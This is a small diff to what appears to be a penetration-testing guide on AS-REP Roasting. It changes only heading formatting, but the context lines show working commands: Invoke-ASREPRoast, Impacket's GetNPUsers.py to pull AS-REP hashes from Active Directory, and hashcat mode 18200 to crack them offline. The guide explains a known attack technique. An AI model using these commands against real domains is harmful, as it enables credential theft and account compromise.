@@ -72,13 +72,13 @@ To use the ASREPRoast PowerShell script for AS-REP Roasting, download it from th
 
 `Invoke-ASREPRoast | select -ExpandProperty Hash`
 
-**Using Impacket for AS-REP Roasting**
+> * **Using Impacket for AS-REP Roasting**
 
 To use Impacket for AS-REP Roasting, run the GetNPUsers.py script with the appropriate parameters. This will extract the user hash with the AS_REP message, which can then be used for offline password cracking.
 
 `python GetNPUsers.py <domain_name>/<domain_user>:<domain_user_password> -request -format <hashcat/john> -outputfile <output>`
 
-**Cracking with a Dictionary of Passwords**
+> * **Cracking with a Dictionary of Passwords**
 
 `hashcat -m 18200 -a 0 <output> <passwords_file>`
 
